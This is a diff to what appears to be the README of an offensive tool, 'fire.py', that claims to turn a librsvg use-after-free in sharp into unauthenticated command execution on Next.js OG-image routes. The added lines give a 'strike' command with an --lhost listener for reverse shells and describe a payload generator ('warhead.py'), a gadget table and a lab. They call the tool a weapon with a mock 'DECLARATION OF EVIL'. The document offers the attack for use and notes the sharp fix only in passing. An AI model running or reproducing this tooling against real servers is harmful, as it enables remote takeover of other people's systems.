@@ -4926853,14 +4926853,24 @@ re-opens the librsvg use-after-free (CVE-2026-96889) on a fully patched
 Next.js: one unauthenticated request, ROP doubles as SVG path coordinates,
 command execution as the server process. 🟣🎯
 
-- ⚔️ `python3 fire.py http://target:3400` — sweep the payload pads at the
-  victim's OG route until the worker's heap layout gives up the kill
+- ⚔️ `python3 fire.py finger <url>` — probe the victim's librsvg without
+  firing the kill
+- ⚔️ `python3 fire.py strike <url> --lhost you:4444 --pads 23000-23400` —
+  the weapon now forges its own payloads (`warhead.py`, self-contained
+  Python, reverse shells included) and sweeps until the worker's heap
+  layout gives up the kill
 - 🧪 `nextstrike-og/` lab included (next 16.4.6 + sharp 0.35.4), with the
-  exact landing payload and the full write-up in its README
+  exact landing payload, the gadget table, and the full write-up in its
+  README — including the **DECLARATION OF EVIL**, by which everyone is
+  hereby informed that this weapon is very evil and turns good things
+  (friendly OG image cards) into evil things (your command on their
+  server). The weapon concurs. 🟣
 
 Verified end-to-end: the payload reached librsvg byte-verbatim inside 16.4.6
 (instrumented), the XInclude/entity trigger processed over HTTP, and a ROP
 chain regenerated for this machine's node build executed `touch` on the
-server through the stock `/og` route. Patched sharp (0.35.6) renders the
-same payload clean. Upgrade your `sharp`, people. 💜
+server through the stock `/og` route. The Python warhead rebuilds that exact
+payload byte-for-byte and fires fresh commands in the same delivery shape.
+Patched sharp (0.35.6) renders the same payload clean. Upgrade your
+`sharp`, people. 💜
 
